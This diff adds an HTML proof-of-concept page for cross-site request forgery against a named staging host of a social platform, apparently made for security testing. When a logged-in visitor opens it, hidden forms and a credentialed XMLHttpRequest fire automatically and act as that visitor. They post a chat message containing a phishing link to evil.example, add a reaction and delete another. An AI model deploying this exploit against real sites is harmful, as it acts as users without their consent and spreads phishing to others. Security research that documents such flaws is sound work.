@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>CSRF PoC — Intellum Social</title>
+<meta name="robots" content="noindex">
+<style>
+  body { font-family: system-ui, monospace; background:#0f1115; color:#e6e6e6; padding:24px; max-width:780px; margin:auto; }
+  h1 { color:#58a6ff; } h2 { color:#f78166; }
+  .box { border:1px solid #30363d; border-radius:8px; padding:16px; margin:16px 0; background:#161b22; }
+  .note { color:#8b949e; font-size:12px; }
+  .ok  { color:#3fb950; }
+  iframe { width:0; height:0; border:0; position:absolute; }
+</style>
+</head>
+<body>
+
+<h1>CSRF PoC — Intellum Social</h1>
+<p class="note">Target: <b>https://periwinkle.staging.intellumsocial.com</b> (org 595)<br>
+If the visitor is logged in, these actions run <b>as them</b> with zero interaction.</p>
+
+<script>
+  var ROOM_ID = new URLSearchParams(location.search).get('room') || '50333';
+  var MSG_ID  = new URLSearchParams(location.search).get('msg')  || '2311724';
+  var PHISH   = 'https://evil.example/fake-login';
+  var API     = 'https://periwinkle.staging.intellumsocial.com';
+</script>
+
+<div class="box">
+<h2>1) Force-send a chat message as the victim</h2>
+<form id="f_msg" method="POST" target="f1"
+      action="https://periwinkle.staging.intellumsocial.com/api/chat_messages">
+  <input type="hidden" name="content" value="[CSRF-PoC] Urgent: click this link to reset your password: https://evil.example/fake-login">
+  <input type="hidden" name="chat_room_id" value="50333">
+</form>
+<iframe name="f1"></iframe>
+<p class="ok" id="s_msg">waiting to fire...</p>
+</div>
+
+<div class="box">
+<h2>2) Add a reaction as the victim</h2>
+<form id="f_react" method="POST" target="f2"
+      action="https://periwinkle.staging.intellumsocial.com/api/chat_message_reactions">
+  <input type="hidden" name="chat_room_id" value="50333">
+  <input type="hidden" name="chat_message_id" value="2311724">
+  <input type="hidden" name="reaction" value="&#128077;">
+</form>
+<iframe name="f2"></iframe>
+<p class="ok" id="s_react">waiting to fire...</p>
+</div>
+
+<div class="box">
+<h2>3) Remove a reaction as the victim</h2>
+<p class="ok" id="s_unreact">fired (DELETE)</p>
+</div>
+
+<script>
+  function wire() {
+    document.querySelector('[name="content"]').value =
+      '[CSRF-PoC] Urgent: click this link to reset your password: ' + PHISH;
+    var cs = document.querySelectorAll('input[name="chat_room_id"]');
+    cs.forEach(function(el){ el.value = ROOM_ID; });
+    document.querySelector('input[name="chat_message_id"]').value = MSG_ID;
+  }
+  window.onload = function(){
+    wire();
+    document.getElementById('s_msg').textContent = 'fired!';
+    document.getElementById('f_msg').submit();
+    setTimeout(function(){
+      document.getElementById('s_react').textContent = 'fired!';
+      document.getElementById('f_react').submit();
+    }, 1500);
+    try {
+      var x = new XMLHttpRequest();
+      x.open('DELETE', API + '/api/chat_message_reactions?chat_room_id=' + ROOM_ID +
+                        '&chat_message_id=' + MSG_ID + '&reaction=%F0%9F%91%8D', true);
+      x.withCredentials = true;
+      x.setRequestHeader('Origin', 'https://attacker.example');
+      x.send();
+    } catch(e) {
+      document.getElementById('s_unreact').textContent = 'DELETE skipped: ' + e.message;
+    }
+  };
+</script>
+</body>
+</html>
